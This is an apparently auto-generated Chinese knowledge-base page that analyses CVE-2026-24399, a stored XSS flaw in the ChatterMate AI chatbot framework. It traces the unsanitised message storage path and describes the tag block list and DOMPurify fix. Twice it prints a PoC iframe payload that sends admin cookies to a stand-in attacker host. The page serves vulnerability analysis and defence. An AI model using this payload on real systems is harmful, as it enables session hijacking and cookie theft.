@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-24399：ChatterMate AI 存储型XSS漏洞后端调用链详解 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-24399：ChatterMate AI 存储型XSS漏洞后端调用链详解</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-30
+ · 作者：Wakaka · <a href="https://xz.aliyun.com/news/91515" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+ChatterMate是一个无代码AI聊天机器人代理（Agent）框架，允许用户快速构建AI聊天机器人。CVE-2026-24399是该框架中的一个存储型XSS漏洞，CVSS评分高达9.3（高危）。该漏洞存在于1.0.8及以下版本中，攻击者可通过与AI聊天机器人交互时提交恶意HTML/JavaScript负载（特别是包含JavaScript的&lt;iframe&gt;负载），使恶意脚本被持久化存储并在管理员查看会话数据时执行，进而窃取localStorage令牌和Cookie等敏感客户端数据。该漏洞属于典型的AI Agent应用层安全缺陷——AI代理的消息处理与存储链路缺乏输入安全校验。
+
+时间线：
+- 漏洞影响版本：ChatterMate 1.0.8及以下版本
+- 修复版本：1.0.9（通过后端黑名单过滤与前端DOMPurify净化双重修复）
+- 漏洞披露与分析文章发布：2026-01-30
+
+攻击原理：
+漏洞根因在于AI Agent后端消息处理调用链全程无输入净化：
+1. 攻击者在聊天界面发送包含&lt;iframe src=&#34;javascript:...&#34;&gt;的消息；
+2. 后端通过data.get(&#39;message&#39;, &#39;&#39;).strip()获取用户会话数据；
+3. ChatAgent.create_async实例化代理后，调用chat_agent.get_response()处理消息；
+4. ChatAgent.get_response内部调用chat_repo.create_message()将用户消息与AI响应写入数据库；
+5. ChatRepository.create_message中未对message_data[&#39;message&#39;]做任何安全处理，直接通过ChatHistory(**message_data)解包，而ChatHistory模型中message字段仅定义为Column(String, nullable=False)，无内容校验；
+6. 恶意数据经db.add/commit持久化入库；
+7. 管理员在后台查看用户会话记录时，恶意JavaScript在浏览器环境执行，实现客户端注入与Cookie窃取。
+
+攻击详情：
+POC负载形如：&lt;iframe src=&#34;javascript:fetch(&#39;https://attacker-server.com/steal?data=&#39;+encodeURIComponent(document.cookie))&#34;&gt;，通过fetch将管理员Cookie外传至攻击者服务器。修复方案分两层：
+- 后端：引入dangerous_tags黑名单（涵盖script、iframe、frame、object、embed、svg、math、form、a、img等30余个危险标签）对用户输入进行过滤；
+- 前端：采用DOMPurify深度净化，包括FORBID_TAGS禁用危险标签、FORBID_ATTR禁用on*事件及href/src资源加载属性、ALLOWED_TAGS仅放行纯文本格式标签、uponSanitizeElement钩子移除svg/math/a/img、afterSanitizeAttributes钩子检测（含解码检测）javascript: URI并移除含expression()/behavior:的style。
+
+攻击特征：
+1. 攻击入口为AI聊天交互界面，恶意负载借助AI Agent的正常消息流转通道进入系统；
+2. 属于存储型（持久化）XSS，恶意数据写入数据库后长期潜伏，危害范围大于反射型XSS；
+3. 触发条件为管理员查看用户会话数据，实现&#39;低权限用户注入→高权限管理员触发&#39;的权限放大效果；
+4. 危害表现为客户端敏感数据泄露（Cookie、localStorage令牌），可导致会话劫持；
+5. 漏洞本质是AI Agent框架在消息输入、模型响应、数据存储全链路缺失输出编码与输入过滤，属于AI Agent系统安全治理中输入/输出安全边界的典型案例，而非针对AI模型本身的对抗攻击或提示词注入。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:25:52</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞简介
+ChatterMate 是一个无代码的 AI 聊天机器人代理框架。在1.0.8及以下版本中，聊天机器人在提供恶意HTML/JavaScript负载时接受并执行。具体来说，包含JavaScript的&lt;iframe&gt;负载：URI可以在浏览器环境中被处理和执行。这允许访问敏感的客户端数据，如localStorage令牌和Cookie，从而实现客户端注入。这个问题在1.0.9版本中已经修复。
+漏洞影响
+版本：&lt; 1.0.9
+评分：
+9.3（高危）
+​
+漏洞分析
+攻击者和ai交互时发送
+&lt;iframe src=&#34;javascript:fetch(&#39;https://attacker-server.com/steal?data=&#39;+encodeURIComponent(document.cookie))&#34;&gt;
+后端响应调用链
+​
+message = data.get(&#39;message&#39;, &#39;&#39;).strip()
+这里获取用户会话数据
+chat_agent = await ChatAgent.create_async
+实例化ChatAgent
+​
+response = await chat_agent.get_response(
+                    message=message,
+                    session_id=chat_agent.agent.session_id,
+                    org_id=org_id,
+                    agent_id=session[&#39;agent_id&#39;],
+                    customer_id=customer_id)
+AI回复时，调用chat_agent.get_response也就是ChatAgent.get_response接收用户会话数据message
+​
+接下来跳到ChatAgent.getresponse处看看
+chat_repo = ChatRepository(db)
+                
+                self.agent.session_id = session_id
+
+                # Create user message
+                chat_repo.create_message({
+                    &#34;message&#34;: message,
+                    &#34;message_type&#34;: &#34;user&#34;,
+                    &#34;session_id&#34;: session_id,
+                    &#34;organization_id&#34;: org_id,
+                    &#34;agent_id&#34;: agent_id,
+                    &#34;customer_id&#34;: customer_id,
+                    &#34;attributes&#34;: {}
+                })
+调用chat_repo.create_message存储用户会话数据message
+同时
+chat_repo.create_message({
+            &#34;message&#34;: updated_response.message,
+            &#34;message_type&#34;: &#34;bot&#34;,
+            &#34;session_id&#34;: session_id,
+            &#34;organization_id&#34;: org_id,
+            &#34;agent_id&#34;: agent_id,
+            &#34;customer_id&#34;: customer_id,
+            &#34;attributes&#34;: attributes
+        })
+调用chat_repo.create_message进行AI响应
+​
+接下来跳到chat_repo.create_message
+代码中没有对message_data[&#39;message&#39;]做处理
+message = ChatHistory(**message_data)
+这里message_data字典传入ChatHistory进行解包
+跳到ChatHistory查看内容
+message = Column(String, nullable=False)
+只定义了数据类型，没有对message的内容进行检查
+​
+回到
+chat_repo.create_message
+message = ChatHistory(**message_data)
+            self.db.add(message)
+            self.db.commit()
+            self.db.refresh(message)
+解包之后将用户会话数据message传入数据库
+上面的整个用户会话数据传输流程都没有安全检查，从而导致了恶意数据写入数据库，从而使得管理员在查看用户会话数据时触发XSS，使得管理员COOKIE泄露
+漏洞修复
+dangerous_tags = [
+        &#39;script&#39;, &#39;iframe&#39;, &#39;frame&#39;, &#39;frameset&#39;, &#39;object&#39;, &#39;embed&#39;, 
+        &#39;applet&#39;, &#39;base&#39;, &#39;link&#39;, &#39;meta&#39;, &#39;style&#39;, &#39;svg&#39;, &#39;math&#39;,
+        &#39;form&#39;, &#39;input&#39;, &#39;button&#39;, &#39;textarea&#39;, &#39;select&#39;, &#39;option&#39;,
+        &#39;xml&#39;, &#39;xss&#39;, &#39;import&#39;, &#39;video&#39;, &#39;audio&#39;, &#39;track&#39;, &#39;source&#39;,
+        &#39;canvas&#39;, &#39;details&#39;, &#39;template&#39;, &#39;slot&#39;, &#39;noscript&#39;,
+        &#39;marquee&#39;, &#39;bgsound&#39;, &#39;keygen&#39;, &#39;command&#39;,
+        &#39;a&#39;, &#39;img&#39;, &#39;area&#39;, &#39;map&#39;  # Block links and images to prevent external resource loading
+    ]
+使用
+dangerous_tags对用户输入进行过滤
+​
+上面是对后端的，下面是对前端的
+​
+FORBID_TAGS:
+禁用所有危险标签（包括 &lt;a&gt;, &lt;img&gt;）
+FORBID_ATTR:
+禁用所有 on* 事件 + 资源加载属性（href, src）
+ALLOWED_TAGS:
+仅允许纯文本格式标签
+ALLOWED_ATTR:
+仅允许 class, title 等无害属性
+​
+uponSanitizeElement
+: 额外移除 &lt;svg&gt;, &lt;math&gt;, &lt;a&gt;, &lt;img&gt;
+对 &lt;a&gt;：保留文本内容，
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
